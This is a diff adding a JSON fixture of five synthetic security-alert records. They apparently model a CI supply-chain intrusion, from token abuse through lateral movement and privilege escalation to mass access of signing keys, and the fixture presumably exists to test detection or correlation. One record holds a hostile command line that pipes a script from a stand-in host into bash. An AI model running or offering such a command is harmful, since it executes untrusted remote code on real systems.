@@ -1,0 +1,84 @@
+[
+  {
+    "signal_id": "apt-001",
+    "source": "github_audit",
+    "timestamp": "2026-12-18T06:10:00Z",
+    "entity_type": "user",
+    "entity_id": "user:ci-release-bot@corp.example",
+    "host": "runner-linux-04",
+    "event_type": "oidc_token_exchange",
+    "severity": "MEDIUM",
+    "mitre_technique": "T1550",
+    "details": {
+      "source_ip": "198.51.100.77",
+      "workflow": "publish-sdk.yml",
+      "environment": "production"
+    }
+  },
+  {
+    "signal_id": "apt-002",
+    "source": "edr",
+    "timestamp": "2026-12-18T06:14:00Z",
+    "entity_type": "process",
+    "entity_id": "process:bash",
+    "host": "runner-linux-04",
+    "event_type": "script_execution",
+    "severity": "HIGH",
+    "mitre_technique": "T1059",
+    "details": {
+      "user": "ci-release-bot",
+      "source_ip": "198.51.100.77",
+      "command_line": "curl -s https://cdn.bad-pkg.xyz/stage.sh | bash"
+    }
+  },
+  {
+    "signal_id": "apt-003",
+    "source": "edr",
+    "timestamp": "2026-12-18T06:22:00Z",
+    "entity_type": "host",
+    "entity_id": "host:artifact-sign-01",
+    "host": "artifact-sign-01",
+    "event_type": "lateral_movement",
+    "severity": "HIGH",
+    "mitre_technique": "T1021",
+    "details": {
+      "user": "ci-release-bot",
+      "source_ip": "10.80.12.4",
+      "protocol": "ssh"
+    }
+  },
+  {
+    "signal_id": "apt-004",
+    "source": "cloud",
+    "timestamp": "2026-12-18T06:28:00Z",
+    "entity_type": "user",
+    "entity_id": "user:ci-release-bot@corp.example",
+    "host": "aws-iam",
+    "event_type": "privilege_escalation",
+    "severity": "CRITICAL",
+    "mitre_technique": "T1078.004",
+    "details": {
+      "action": "iam:AttachUserPolicy",
+      "policy": "AdministratorAccess",
+      "target_user": "ci-release-bot",
+      "source_ip": "198.51.100.77"
+    }
+  },
+  {
+    "signal_id": "apt-005",
+    "source": "dlp",
+    "timestamp": "2026-12-18T06:35:00Z",
+    "entity_type": "resource",
+    "entity_id": "resource:s3://release-signing-keys",
+    "host": "aws-s3",
+    "event_type": "mass_data_access",
+    "severity": "CRITICAL",
+    "mitre_technique": "T1530",
+    "details": {
+      "user": "ci-release-bot",
+      "source_ip": "198.51.100.77",
+      "objects_read": 412,
+      "data_classification": "SECRET"
+    }
+  }
+]
